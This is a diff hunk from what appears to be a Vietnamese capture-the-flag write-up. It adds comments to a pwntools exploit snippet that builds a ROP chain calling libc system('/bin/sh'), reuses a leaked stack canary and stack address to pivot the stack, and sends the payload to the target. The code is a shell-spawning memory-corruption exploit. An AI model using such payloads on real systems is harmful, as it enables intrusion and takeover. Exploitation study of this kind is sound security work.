@@ -1326,10 +1326,10 @@ Vì thế cần tạo payload chứa ROPchain, ghi đè saved rbp stack pivot v�
 pop_rdi=libc.address+0x000000000003d61d
 
 payload=p64(pop_rdi) + p64(next(libc.search(b'/bin/sh')))
-payload+=p64(libc.sym['system'])
+payload+=p64(libc.sym['system'])	#ROPchain
 payload+=p64(canary)
-payload+=p64(stack_leak)
-payload+=b'\xa0'
+payload+=p64(stack_leak)	#stack pivot
+payload+=b'\xa0'		#leave ,ret 
 p.sendafter(b'>',payload)
 ```
 
